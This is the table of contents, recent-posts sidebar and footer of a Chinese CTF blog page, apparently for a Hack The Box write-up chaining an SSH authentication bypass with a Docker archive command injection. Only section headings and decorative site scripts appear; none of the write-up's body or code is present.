class="toc-content"><ol class="toc"><li class="toc-item toc-level-2"><a class="toc-link" href="#0-%E7%8E%AF%E5%A2%83%E4%B8%8E%E5%85%A8%E5%B1%80"><span class="toc-number">1.</span> <span class="toc-text">0. 环境与全局</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#0-1-%E5%85%88%E7%BA%A0%E6%AD%A3%E4%B8%80%E4%B8%AA%E5%AE%B9%E6%98%93%E6%B7%B7%E7%9A%84%E7%82%B9%EF%BC%9AKali-%E6%9C%89%E4%B8%A4%E4%B8%AA-IP"><span class="toc-number">1.1.</span> <span class="toc-text">0.1 先纠正一个容易混的点：Kali 有两个 IP</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#0-2-%E6%94%BB%E5%87%BB%E9%93%BE%E5%85%A8%E8%B2%8C"><span class="toc-number">1.2.</span> <span class="toc-text">0.2 攻击链全貌</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#1-%E4%BF%A1%E6%81%AF%E6%94%B6%E9%9B%86%EF%BC%9A%E6%AF%8F%E6%9D%A1%E8%BE%93%E5%87%BA%E5%88%B0%E5%BA%95%E6%9C%89%E4%BB%80%E4%B9%88%E7%94%A8"><span class="toc-number">2.</span> <span class="toc-text">1. 信息收集：每条输出到底有什么用</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#1-1-%E5%85%A8%E7%AB%AF%E5%8F%A3%E6%89%AB%E6%8F%8F%EF%BC%88%E6%AF%8F%E4%B8%AA%E5%8F%82%E6%95%B0%E9%83%BD%E8%AF%B4%E6%98%8E%E7%99%BD%EF%BC%89"><span class="toc-number">2.1.</span> <span class="toc-text">1.1 全端口扫描（每个参数都说明白）</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#1-2-%E7%89%88%E6%9C%AC%E6%8E%A2%E6%B5%8B%EF%BC%9A%E8%BF%99%E4%B8%80%E6%9D%A1%E5%91%BD%E4%BB%A4%E5%86%B3%E5%AE%9A%E4%BA%86%E6%95%B4%E5%8F%B0%E6%9C%BA%E5%99%A8%E7%9A%84%E6%89%93%E6%B3%95"><span class="toc-number">2.2.</span> <span class="toc-text">1.2 版本探测：这一条命令决定了整台机器的打法</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#1-3-Web%EF%BC%9A%E5%85%88%E7%A1%AE%E8%AE%A4%E8%BF%99%E5%A0%B5%E5%A2%99%E6%9C%89%E5%A4%9A%E5%8E%9A"><span class="toc-number">2.3.</span> <span class="toc-text">1.3 Web：先确认这堵墙有多厚</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#2-%E6%BC%8F%E6%B4%9E%E4%B8%80%EF%BC%9ACVE-2026-123158%EF%BC%88SSHole%EF%BC%89"><span class="toc-number">3.</span> <span class="toc-text">2. 漏洞一：CVE-2026-123158（SSHole）</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#2-1-%E8%BF%99%E4%B8%AA%E6%BC%8F%E6%B4%9E%E7%9A%84%E5%AE%98%E6%96%B9%E5%AE%9A%E4%B9%89"><span class="toc-number">3.1.</span> <span class="toc-text">2.1 这个漏洞的官方定义</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#2-2-%E6%A0%B9%E5%9B%A0%EF%BC%9A%E4%B8%80%E4%B8%AA%E5%A4%B1%E8%B4%A5%E8%BF%94%E5%9B%9E%E5%80%BC%EF%BC%8C%E6%81%B0%E5%A5%BD%E7%AD%89%E4%BA%8E%E2%80%9D%E6%B2%A1%E6%9C%89%E5%AF%86%E7%A0%81%E2%80%9D%E7%9A%84%E6%A0%87%E8%AE%B0"><span class="toc-number">3.2.</span> <span class="toc-text">2.2 根因：一个失败返回值，恰好等于”没有密码”的标记</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#2-3-%E4%B8%BA%E4%BB%80%E4%B9%88%E8%A6%81%E8%BE%93%E4%B8%A4%E6%AC%A1%E5%AF%86%E7%A0%81"><span class="toc-number">3.3.</span> <span class="toc-text">2.3 为什么要输两次密码</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#2-4-%E8%A7%A6%E5%8F%91%E6%9D%A1%E4%BB%B6%EF%BC%88%E5%85%AD%E6%9D%A1%EF%BC%8C%E7%BC%BA%E4%B8%80%E4%B8%8D%E5%8F%AF%EF%BC%89"><span class="toc-number">3.4.</span> <span class="toc-text">2.4 触发条件（六条，缺一不可）</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#2-5-%E6%9C%80%E5%B0%8F%E5%8F%AF%E7%94%A8%E8%84%9A%E6%9C%AC"><span class="toc-number">3.5.</span> <span class="toc-text">2.5 最小可用脚本</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#2-6-%E4%BF%AE%E5%A4%8D%E6%96%B9%E6%A1%88"><span class="toc-number">3.6.</span> <span class="toc-text">2.6 修复方案</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#3-%E4%BB%8E-shell-%E5%88%B0%E5%87%AD%E6%8D%AE%EF%BC%9A%E4%BD%8E%E6%9D%83%E9%99%90%E7%AC%AC%E4%B8%80%E4%BB%B6%E4%BA%8B%E6%98%AF%E7%BF%BB%E5%AE%B6%E7%9B%AE%E5%BD%95"><span class="toc-number">4.</span> <span class="toc-text">3. 从 shell 到凭据：低权限第一件事是翻家目录</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#4-%E6%A8%AA%E5%90%91%E5%88%B0-bob%EF%BC%9Auser-txt"><span class="toc-number">5.</span> <span class="toc-text">4. 横向到 bob：user.txt</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#5-%E6%89%93%E5%BC%80-Web%EF%BC%9A%E4%BB%8E-status-%E9%A1%B5%E8%AF%BB%E5%87%BA%E6%94%BB%E5%87%BB%E9%9D%A2"><span class="toc-number">6.</span> <span class="toc-text">5. 打开 Web：从 status 页读出攻击面</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#6-%E6%BC%8F%E6%B4%9E%E4%BA%8C%EF%BC%9ACVE-2026-41567%EF%BC%88Docker-archive-%E5%91%BD%E4%BB%A4%E6%B3%A8%E5%85%A5%EF%BC%89"><span class="toc-number">7.</span> <span class="toc-text">6. 漏洞二：CVE-2026-41567（Docker archive 命令注入）</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#6-1-%E5%AE%98%E6%96%B9%E5%AE%9A%E4%B9%89"><span class="toc-number">7.1.</span> <span class="toc-text">6.1 官方定义</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#6-2-%E6%A0%B9%E5%9B%A0%EF%BC%9Adaemon-%E5%8E%BB%E2%80%9D%E5%AE%B9%E5%99%A8%E7%9A%84%E6%96%87%E4%BB%B6%E7%B3%BB%E7%BB%9F%E2%80%9D%E9%87%8C%E6%89%BE%E8%A7%A3%E5%8E%8B%E7%A8%8B%E5%BA%8F"><span class="toc-number">7.2.</span> <span class="toc-text">6.2 根因：daemon 去”容器的文件系统”里找解压程序</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#6-3-%E8%A7%A6%E5%8F%91%E6%9D%A1%E4%BB%B6%EF%BC%88%E4%BA%94%E6%9D%A1%EF%BC%8C%E7%BC%BA%E4%B8%80%E4%B8%8D%E5%8F%AF%EF%BC%89"><span class="toc-number">7.3.</span> <span class="toc-text">6.3 触发条件（五条，缺一不可）</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#6-4-%E5%85%88%E7%94%A8%E6%8E%A2%E9%92%88%E7%A1%AE%E8%AE%A4%EF%BC%8C%E5%86%8D%E5%86%99%E5%88%A9%E7%94%A8%EF%BC%88%E8%BF%99%E4%B8%80%E6%AD%A5%E5%88%AB%E8%B7%B3%EF%BC%89"><span class="toc-number">7.4.</span> <span class="toc-text">6.4 先用探针确认，再写利用（这一步别跳）</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#6-5-%E6%9C%80%E7%BB%88%E5%88%A9%E7%94%A8%EF%BC%8820-%E8%A1%8C%EF%BC%89"><span class="toc-number">7.5.</span> <span class="toc-text">6.5 最终利用（20 行）</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#6-6-%E6%83%B3%E8%A6%81%E4%BA%A4%E4%BA%92%E5%BC%8F-shell%EF%BC%9F%E8%BF%99%E9%87%8C%E6%9C%89%E4%B8%AA%E5%9D%91"><span class="toc-number">7.6.</span> <span class="toc-text">6.6 想要交互式 shell？这里有个坑</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#6-7-%E4%BF%AE%E5%A4%8D%E6%96%B9%E6%A1%88"><span class="toc-number">7.7.</span> <span class="toc-text">6.7 修复方案</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#7-%E5%A4%8D%E7%9B%98%EF%BC%9A%E8%BF%99%E5%8F%B0%E6%9C%BA%E5%99%A8%E7%9C%9F%E6%AD%A3%E6%95%99%E4%BA%86%E4%BB%80%E4%B9%88"><span class="toc-number">8.</span> <span class="toc-text">7. 复盘：这台机器真正教了什么</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#7-1-%E4%B8%A4%E4%B8%AA%E6%BC%8F%E6%B4%9E%E5%AF%B9%E7%85%A7"><span class="toc-number">8.1.</span> <span class="toc-text">7.1 两个漏洞对照</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#7-2-%E4%BA%94%E6%9D%A1%E8%83%BD%E5%B8%A6%E8%B5%B0%E7%9A%84%E7%BB%8F%E9%AA%8C"><span class="toc-number">8.2.</span> <span class="toc-text">7.2 五条能带走的经验</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#7-3-%E8%B8%A9%E5%9D%91%E9%80%9F%E6%9F%A5%E8%A1%A8%EF%BC%88%E9%83%BD%E6%98%AF%E5%AE%9E%E6%B5%8B%E6%92%9E%E5%88%B0%E7%9A%84%EF%BC%89"><span class="toc-number">8.3.</span> <span class="toc-text">7.3 踩坑速查表（都是实测撞到的）</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#8-%E5%8F%82%E8%80%83"><span class="toc-number">9.</span> <span class="toc-text">8. 参考</span></a></li></ol></div></div><div class="card-widget card-recent-post"><div class="item-headline"><i class="fas fa-history"></i><span>最新文章</span></div><div class="aside-list"><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/11/29/HTB-DoubleTake-SSH%E8%AE%A4%E8%AF%81%E7%BB%95%E8%BF%87%E5%88%B0Docker%E8%A7%A3%E5%8E%8B%E6%8F%90%E6%9D%83/" title="HTB DoubleTake：SSHole 认证绕过 + Docker 解压提权">HTB DoubleTake：SSHole 认证绕过 + Docker 解压提权</a><time datetime="2026-11-29T13:40:00.000Z" title="发表于 2026-11-29 21:40:00">2026-11-29</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/09/09/NoLogin-%E9%9D%99%E6%80%81%E6%A8%A1%E6%9D%BF%E6%B3%84%E9%9C%B2%E9%9A%90%E8%97%8F%E6%8E%A5%E5%8F%A3/" title="NoLogin(静态模板泄露隐藏接口)">NoLogin(静态模板泄露隐藏接口)</a><time datetime="2026-09-09T07:00:00.000Z" title="发表于 2026-09-09 15:00:00">2026-09-09</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/08/17/HTTP%E8%AF%B7%E6%B1%82%E8%B5%B0%E7%A7%81-CL.TE%E4%B8%8ETE.TE-%E9%BB%91%E5%B8%82smuggling%E9%A2%98%E8%A7%A3/" title="HTTP请求走私-CL.TE与TE.TE(黑市smuggling题解)">HTTP请求走私-CL.TE与TE.TE(黑市smuggling题解)</a><time datetime="2026-08-17T13:00:00.000Z" title="发表于 2026-08-17 21:00:00">2026-08-17</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/06/17/DASCTF-Cookie-SSTI%E6%B3%A8%E5%85%A5(BJDCTF2020-Cookie-is-so-stable)/" title="[BJDCTF2020]Cookie is so stable(cookie+Twig模板注入)">[BJDCTF2020]Cookie is so stable(cookie+Twig模板注入)</a><time datetime="2026-06-17T06:30:00.000Z" title="发表于 2026-06-17 14:30:00">2026-06-17</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/06/10/%E5%82%BBfufu%E7%9A%84%E5%B7%A5%E4%BD%9C%E6%97%A5/" title="[PWNHUB 公开赛 2018]傻fufu的工作日(文件上传数组键名差异漏洞)">[PWNHUB 公开赛 2018]傻fufu的工作日(文件上传数组键名差异漏洞)</a><time datetime="2026-06-10T13:30:00.000Z" title="发表于 2026-06-10 21:30:00">2026-06-10</time></div></div></div></div></div></div></main><footer id="footer"><div class="footer-other"><div class="footer-copyright"><span class="copyright">&copy;&nbsp;2025 - 2026 By 忆念</span><span class="framework-info"><span>框架 </span><a target="_blank" rel="noopener" href="https://hexo.io">Hexo 8.1.1</a><span class="footer-separator">|</span><span>主题 </span><a target="_blank" rel="noopener" href="https://github.com/jerryc127/hexo-theme-butterfly">Butterfly 5.5.4</a></span></div><div class="footer_custom_text"><i class="fas fa-pencil-alt"></i> 总字数 <span id="wordCount">0</span> 字 | <i class="fas fa-heartbeat"></i> 已运行 <span id="runtime"></span></div></div></footer></div><div id="rightside"><div id="rightside-config-hide"><button id="readmode" type="button" title="阅读模式"><i class="fas fa-book-open"></i></button><button id="darkmode" type="button" title="日间和夜间模式切换"><i class="fas fa-adjust"></i></button><button id="hide-aside-btn" type="button" title="单栏和双栏切换"><i class="fas fa-arrows-alt-h"></i></button></div><div id="rightside-config-show"><button id="rightside-config" type="button" title="设置"><i class="fas fa-cog fa-spin"></i></button><button class="close" id="mobile-toc-button" type="button" title="目录"><i class="fas fa-list-ul"></i></button><button id="go-up" type="button" title="回到顶部"><span class="scroll-percent"></span><i class="fas fa-arrow-up"></i></button></div></div><div><script src="/js/utils.js?v=5.5.4"></script><script src="/js/main.js?v=5.5.4"></script><script src="https://cdn.jsdelivr.net/npm/@fancyapps/ui@6.1.9/dist/fancybox/fancybox.umd.min.js"></script><div class="js-pjax"></div><script>window.onload=function(){var n=document.createElement('canvas');n.id='snow-canvas';n.style='position:fixed;top:0;left:0;width:100%;height:100%;pointer-events:none;z-index:9999';document.body.appendChild(n);var c=n.getContext('2d'),w=window.innerWidth,h=window.innerHeight;n.width=w;n.height=h;var s=[];for(var i=0;i<100;i++){s.push({x:Math.random()*w,y:Math.random()*h,r:Math.random()*4+1,d:Math.random()*1+0.5})}function d(){c.clearRect(0,0,w,h);c.fillStyle='rgba(255,255,255,0.8)';c.beginPath();for(var i=0;i<s.length;i++){var p=s[i];c.moveTo(p.x,p.y);c.arc(p.x,p.y,p.r,0,Math.PI*2,true);p.y+=p.d;if(p.y>h){p.y=-p.r;p.x=Math.random()*w}}c.fill();requestAnimationFrame(d)}d();window.addEventListener('resize',function(){w=window.innerWidth;h=window.innerHeight;n.width=w;n.height=h})};</script><canvas class="fireworks" mobile="true"></canvas><script src="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/dist/fireworks.min.js"></script><script id="click-heart" src="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/dist/click-heart.min.js" async="async" mobile="true"></script><script id="click-show-text" src="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/dist/click-show-text.min.js" data-mobile="true" data-text="❤️ 开心,✨ 努力,🍀 幸运" data-fontsize="15px" data-random="false" async="async"></script><script async data-pjax src="//busuanzi.ibruce.info/busuanzi/2.3/busuanzi.pure.mini.js"></script><div id="local-search"><div class="search-dialog"><nav class="search-nav"><span class="search-dialog-title">搜索</span><i class="fas fa-spinner fa-pulse" id="loading-status" hidden="hidden"></i><button class="search-close-button"><i class="fas fa-times"></i></button></nav><div class="text-center" id="loading-database"><i class="fas fa-spinner fa-pulse"></i><span>  数据加载中</span></div><div class="local-search-input"><input placeholder="搜索文章" type="text"/></div><hr/><div id="local-search-results"></div><div class="ais-Pagination" id="local-search-pagination" style="display:none;"><ul class="ais-Pagination-list"></ul></div><div id="local-search-stats"></div></div><div id="search-mask"></div><script src="/js/search/local-search.js?v=5.5.4"></script></div></div></body></html>
